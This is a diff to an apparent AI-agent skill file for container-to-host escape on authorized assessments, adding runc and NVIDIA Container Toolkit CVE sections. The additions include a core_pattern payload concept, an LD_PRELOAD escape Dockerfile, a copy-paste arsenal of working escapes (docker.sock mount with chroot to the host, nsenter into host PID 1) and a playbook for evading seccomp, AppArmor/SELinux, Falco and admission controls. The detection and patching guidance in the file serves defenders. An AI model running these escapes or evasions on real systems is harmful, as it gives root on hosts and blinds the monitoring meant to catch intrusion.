@@ -1,7 +1,7 @@
 ---
 name: godmode-container-escape
-description: "Container-to-host escape for authorized container, Kubernetes node, and CI-runner assessments: enumerate the container (amicontained, deepce, capsh), then exploit privileged containers, a mounted Docker/containerd socket, dangerous capabilities (CAP_SYS_ADMIN, CAP_SYS_PTRACE, CAP_DAC_READ_SEARCH), hostPath / host-mount exposure, cgroup-v1 release_agent abuse (CVE-2022-0492), runc breakouts (CVE-2019-5736 /proc/self/exe, Leaky Vessels CVE-2024-21626 WORKDIR fd leak), and host kernel exploits reachable from the container. Load when you have code execution inside a container and need to reach the host, or when triaging container isolation."
-version: "1.0.0"
+description: "Container-to-host escape for authorized container, Kubernetes node, and CI-runner assessments: enumerate the container (amicontained, deepce, capsh), then exploit privileged containers, a mounted Docker/containerd socket, dangerous capabilities (CAP_SYS_ADMIN, CAP_SYS_PTRACE, CAP_DAC_READ_SEARCH), hostPath / host-mount exposure, cgroup-v1 release_agent abuse (CVE-2022-0492), runc breakouts (CVE-2019-5736 /proc/self/exe, Leaky Vessels CVE-2024-21626 WORKDIR fd leak, Nov-2025 procfs-write trio CVE-2025-31133/52565/52881), NVIDIA Container Toolkit escapes (NVIDIAScape CVE-2025-23266), and host kernel exploits reachable from the container. Load when you have code execution inside a container and need to reach the host, or when triaging container isolation."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: container
 surface: "Linux container runtime (Docker / containerd / CRI-O)"
@@ -77,6 +77,22 @@ sources:
   - title: "deepce — Docker Enumeration, Escalation of Privileges and Container Escapes"
     url: "https://github.com/stealthcopter/deepce"
     kind: tool
+  - title: "CNCF — runc container breakout vulnerabilities: a technical overview (CVE-2025-31133/52565/52881)"
+    url: "https://www.cncf.io/blog/2025/11/28/runc-container-breakout-vulnerabilities-a-technical-overview/"
+    date: "2025-11"
+    kind: research
+  - title: "Sysdig — Three runc container escape vulnerabilities (Nov 2025)"
+    url: "https://sysdig.com/blog/runc-container-escape-vulnerabilities"
+    date: "2025-11"
+    kind: research
+  - title: "Ubuntu — USN-7851-1: runC vulnerabilities"
+    url: "https://ubuntu.com/security/notices/USN-7851-1"
+    date: "2025-11"
+    kind: advisory
+  - title: "Wiz — NVIDIAScape: NVIDIA Container Toolkit container escape (CVE-2025-23266)"
+    url: "https://www.wiz.io/blog/nvidia-ai-vulnerability-cve-2025-23266-nvidiascape"
+    date: "2025-07"
+    kind: research
 ---
 
 # Container Escape — Container-to-Host Breakout Methodology
@@ -224,6 +240,39 @@ cat /proc/self/fd/<n>/../../../../etc/hostname   # host file via the leaked desc
 
 Fixed in runc 1.1.12 (verify the running version: `runc --version` on the node, or infer from the host package). Sibling Leaky Vessels bugs affect BuildKit/buildx (CVE-2024-23651/23652/23653) at image *build* time.
 
+### runc procfs-write trio — CVE-2025-31133 / 52565 / 52881 (Nov 2025)
+
+Three Aleksa Sarai-disclosed runc bugs (fixed in **runc 1.2.8 / 1.3.3 / 1.4.0-rc.3**) all share one primitive: a container-controlled symlink races runc's bind-mount setup so that a write runc intends for a benign device lands on a sensitive `/proc` file instead — most dangerously `/proc/sys/kernel/core_pattern` (→ host code execution when a process crashes) or `/proc/sysrq-trigger`.
+
+| CVE | Bind target runc trusts | Abuse |
+|---|---|---|
+| **CVE-2025-31133** | masked-path mount over `/dev/null` | swap `/dev/null` for a symlink → masked `/proc` path is bind-mounted writable |
+| **CVE-2025-52565** | `/dev/console` (`/dev/pts/$n`) setup | replace `/dev/pts/$n` with a symlink into `/proc` before runc mounts it |
+| **CVE-2025-52881** | generic procfs write path | redirect runc's own procfs writes; **bypasses SELinux/AppArmor** (incomplete fix of CVE-2019-16884) |
+
+```bash
+# These trigger at CONTAINER CREATION, not exec — exploitable via a crafted image/compose:
+#   custom mount configs, Dockerfile `RUN --mount=...`, or a malicious OCI config.
+# Concept (authorized test image): inside the container, pre-create the racing symlink so that
+# the path runc mounts resolves to /proc/sys/kernel/core_pattern, then write a host handler:
+#   echo '|/proc/%P/root/payload' > <mapped-procfs>/sys/kernel/core_pattern
+# and crash any process -> host runs payload as root. Study the Sysdig/CNCF PoCs before use.
+runc --version   # <1.2.8, <1.3.3, or 1.4.0-rc.1/rc.2 = vulnerable
+```
+
+OPSEC: **SELinux/AppArmor will not save a 52881 target** — patching runc is the only reliable fix. See [`arsenal.md`](arsenal.md) for the full symlink-race walkthrough and [`bypasses.md`](bypasses.md) for the LSM-bypass note.
+
+### NVIDIA Container Toolkit — NVIDIAScape CVE-2025-23266 (GPU/AI nodes)
+
+On GPU/AI workloads using the NVIDIA Container Toolkit (NCT ≤ 1.17.7), a misconfigured OCI `createContainer` hook runs with host privileges and honours `LD_PRELOAD` from the image's own environment, so a **three-line Dockerfile** escapes to the host. Wiz estimated ~37% of GPU-enabled environments exposed; reported at Pwn2Own Berlin (May 2025), fixed in **NCT 1.17.8 / GPU Operator 25.3.1**. Related: CVE-2024-0132 (original, incompletely patched) and the CVE-2025-23359 TOCTOU follow-up.
+
+```dockerfile
+# Authorized test image shape — the hook executes the preloaded lib on the HOST
+FROM busybox
+ENV LD_PRELOAD=/proc/self/cwd/poc.so
+# poc.so's constructor runs with host privileges during createContainer hook setup
+```
+
 ### CAP_SYS_PTRACE + hostPID — inject into a host process
 
 With `CAP_SYS_PTRACE` and the host PID namespace shared (`hostPID: true`), you can attach to a host-side process and inject shellcode, inheriting its (often root) context on the host.
@@ -255,10 +304,39 @@ If nothing above applies, the remaining surface is the host kernel via syscalls 
 
 ---
 
+## Command Arsenal
+
+The blocks above cover the common path. The **full, copy-paste arsenal** — exhaustive enumeration (amicontained/deepce/capsh/kdigger, cgroup-v1-vs-v2 detection, namespace-inode comparison, device/mount discovery), the complete socket-abuse set (Docker REST API, containerd `ctr`, CRI `crictl`, Podman), the full `release_agent` escape for cgroup v1 **and** the cgroup-v2 variants, every capability primitive (`CAP_SYS_ADMIN`, `CAP_SYS_PTRACE`, `CAP_DAC_READ_SEARCH`/Shocker, `CAP_SYS_MODULE`, `CAP_DAC_OVERRIDE`), per-CVE runc/BuildKit/NVIDIA walkthroughs, hostPath/host-mount harvesting, `nsenter` host-PID-1 entry, and the kernel-LPE selection matrix — is in [`arsenal.md`](arsenal.md). Load it when you need the exhaustive set for a specific capability, socket, or CVE.
+
+Minimum high-signal set:
+```bash
+# triage in one screen
+cat /proc/1/cgroup; grep -E 'Cap(Eff|Bnd)|Seccomp' /proc/self/status; ls -la /.dockerenv /run/.containerenv 2>/dev/null
+capsh --decode=$(grep CapEff /proc/self/status|awk '{print $2}')          # name the caps
+mount|grep -Ei 'docker.sock|containerd.sock|/host|hostpath'; ls -la /var/run/docker.sock 2>/dev/null
+# fastest wins (in order of reliability)
+docker -H unix:///var/run/docker.sock run -v /:/host --rm -it alpine chroot /host sh   # socket
+nsenter -t 1 -m -u -i -n -p -- id                                                      # shared host ns + caps
+ls /proc/self/fd/ && cat /proc/self/fd/<n>/../../../etc/hostname                        # Leaky Vessels leaked fd
+```
+
+## Bypass Playbook
+
+Container escapes often have to defeat a hardening layer, not just an isolation boundary. Each defense below maps to its evasion and the observable it leaves; the **full playbook** (seccomp-profile gap analysis, AppArmor/SELinux-aware primitive selection, Falco/Tetragon rule evasion, rootless-vs-userns reasoning, PSA/admission-controller bypass at concept level) is in [`bypasses.md`](bypasses.md).
+
+- **Default seccomp (`Seccomp: 2`)** blocks `mount`, `ptrace`, `open_by_handle_at`, `unshare`, `keyctl` — most classic escapes. *Bypass:* pick a primitive whose syscalls survive the profile (socket abuse and hostPath writes use no blocked syscall), or look for a custom/`unconfined` profile. *Observable:* a blocked syscall returns `EPERM` and is audit-logged.
+- **AppArmor/SELinux** confine file/mount access. *Bypass:* **CVE-2025-52881 redirects runc's own writes and ignores LSM labels** — the one chain where AppArmor/SELinux explicitly do not help; otherwise look for `unconfined`/`privileged` pods. *Observable:* LSM denials in `dmesg`/`audit.log`.
+- **cgroup v2 hosts** have no `release_agent`. *Bypass:* use `/sys/fs/cgroup` delegation or a different primitive; check `/sys/fs/cgroup/cgroup.controllers` first. *Observable:* cgroup mount attempts from inside a container.
+- **Pod Security Admission `restricted` / OPA Gatekeeper / Kyverno** block `privileged`, `hostPath`, `hostPID`, added caps at admission. *Bypass (concept):* find a workload already granted an exception, a mutating webhook that re-adds privilege, or an unguarded namespace; exploit the pod you were given rather than creating one. *Observable:* admission-webhook denials in the API audit log.
+
+---
+
 ## Current Techniques & Recent CVEs
 
 | Date | Technique / CVE | Applies to | Notes / Source |
 |---|---|---|---|
+| 2025-11 | **runc procfs-write trio — CVE-2025-31133 / 52565 / 52881** symlink-race redirects a runc bind-write onto `/proc/sys/kernel/core_pattern` etc. → host root; 52881 **bypasses SELinux/AppArmor** | runc < 1.2.8 / < 1.3.3 / 1.4.0-rc.1-2 | Triggered at container *creation* (custom mounts, `RUN --mount`); CNCF/Sysdig; USN-7851-1 |
+| 2025-07 | **NVIDIAScape — CVE-2025-23266** NVIDIA Container Toolkit `createContainer` OCI hook honours image `LD_PRELOAD` → 3-line-Dockerfile host escape | NCT ≤ 1.17.7 / GPU Operator < 25.3.1 | ~37% of GPU envs exposed; Pwn2Own Berlin; fixed NCT 1.17.8 (Wiz); see also CVE-2024-0132 / CVE-2025-23359 |
 | 2024-01 | **Leaky Vessels — CVE-2024-21626** runc WORKDIR fd leak → container starts with cwd in host namespace | runc ≤ 1.1.11 (Docker/K8s/containerd) | Fixed 1.1.12. Snyk / Red Hat RHSB-2024-001 |
 | 2024-01 | **Leaky Vessels — CVE-2024-23651/23652/23653** BuildKit/buildx build-time escapes | Moby BuildKit < 0.12.5 | Build-time, not runtime; Snyk |
 | 2022-03 | **CVE-2022-0492** cgroup-v1 release_agent escape from *unprivileged* container (missing cap check) | Linux < patched 5.x, cgroup v1 | Unit 42; needs userns + cgroup mount |
@@ -282,6 +360,8 @@ Always confirm the running runtime/kernel version against the vendor advisory be
 - **Runtime telemetry (Falco/Tetragon/eBPF):** `mount` of a cgroup from inside a container; writes to `release_agent`, `notify_on_release`; `open_by_handle_at` from a container; a container process touching `/proc/self/exe` or host overlay `upperdir` paths; `nsenter`/`setns` into host namespaces.
 - **CVE-2024-21626 signature:** container process whose cwd or an open fd resolves to a path *outside* the container rootfs (host mount namespace) — Datadog/Falco rules exist for the leaked-fd pattern.
 - **CVE-2019-5736:** modification of the host `runc` binary; a container binary with a `#!/proc/self/exe` shebang.
+- **CVE-2025-31133/52565/52881 (runc trio):** at container *creation*, a mount source that is a symlink resolving into `/proc`; writes to `/proc/sys/kernel/core_pattern` or `/proc/sysrq-trigger` from the runtime context; a crafted image using `RUN --mount`/custom OCI mounts. Note 52881 evades SELinux/AppArmor, so rely on runtime-behaviour (Falco/Tetragon) and runc version, not LSM denials.
+- **CVE-2025-23266 (NVIDIAScape):** images that set `LD_PRELOAD`/`NVIDIA_*` envs pointing at in-image libraries; the NVIDIA `createContainer` hook spawning unexpected child processes on GPU nodes.
 - **Config/audit:** inventory running containers for `--privileged`, added capabilities, `hostPID/hostNetwork/hostPath`, and socket bind-mounts; alert on new privileged pods.
 - **Hunt:** unexpected root processes on nodes spawned via release_agent; host files modified by container UIDs; cgroup mounts in container audit logs.
 
@@ -291,7 +371,7 @@ Always confirm the running runtime/kernel version against the vendor advisory be
 - **Drop capabilities to the minimum.** `--cap-drop=ALL` then add back only what's needed; never grant `SYS_ADMIN`, `SYS_PTRACE`, `SYS_MODULE`, `DAC_READ_SEARCH` unless unavoidable. Avoid `--privileged`.
 - **Enable seccomp (default profile) and AppArmor/SELinux.** The default seccomp profile blocks `open_by_handle_at`, `mount`, `ptrace`, and the syscalls most escapes need.
 - **Run as non-root** (`USER` in image, `runAsNonRoot: true`, drop setuid) and enable **user namespaces** so container root ≠ host root.
-- **Patch the runtime.** runc ≥ 1.1.12 (Leaky Vessels), current Docker/containerd; keep the host kernel patched (Dirty Pipe, nf_tables).
+- **Patch the runtime.** runc ≥ **1.2.8 / 1.3.3 / 1.4.0-rc.3** (Nov-2025 procfs-write trio) and ≥ 1.1.12 (Leaky Vessels); NVIDIA Container Toolkit ≥ **1.17.8** / GPU Operator ≥ 25.3.1 (NVIDIAScape) on GPU nodes; current Docker/containerd; keep the host kernel patched (Dirty Pipe, nf_tables). Do **not** rely on SELinux/AppArmor against CVE-2025-52881 — only the runc patch fixes it.
 - **Kubernetes:** enforce Pod Security Admission `restricted`, forbid `hostPath`/`hostPID`/`hostNetwork`/privileged via policy (Kyverno/OPA Gatekeeper), set `allowPrivilegeEscalation: false` and a read-only root fs.
 
 ## Engagement Cheatsheet
@@ -326,4 +406,7 @@ docker -H unix:///var/run/docker.sock run -v /:/host --rm -it alpine chroot /hos
 - Unit 42 — CVE-2019-5736 (runc) — https://unit42.paloaltonetworks.com/breaking-docker-via-runc-explaining-cve-2019-5736/
 - Unit 42 — CVE-2022-0492 (cgroups v1) — https://unit42.paloaltonetworks.com/cve-2022-0492-cgroups/
 - Aqua Security — Container Escape (release_agent) — https://www.aquasec.com/blog/threat-alert-container-escape/
+- CNCF — runc breakout technical overview (CVE-2025-31133/52565/52881) — https://www.cncf.io/blog/2025/11/28/runc-container-breakout-vulnerabilities-a-technical-overview/ ; Sysdig — runc container escapes — https://sysdig.com/blog/runc-container-escape-vulnerabilities ; Ubuntu USN-7851-1 — https://ubuntu.com/security/notices/USN-7851-1
+- Wiz — NVIDIAScape (CVE-2025-23266) — https://www.wiz.io/blog/nvidia-ai-vulnerability-cve-2025-23266-nvidiascape
 - Tools: amicontained — https://github.com/genuinetools/amicontained ; deepce — https://github.com/stealthcopter/deepce
+- Companion files in this skill: [`arsenal.md`](arsenal.md) (full enumeration + per-path/per-CVE escape commands), [`bypasses.md`](bypasses.md) (seccomp/LSM/PSA-admission/Falco evasion).
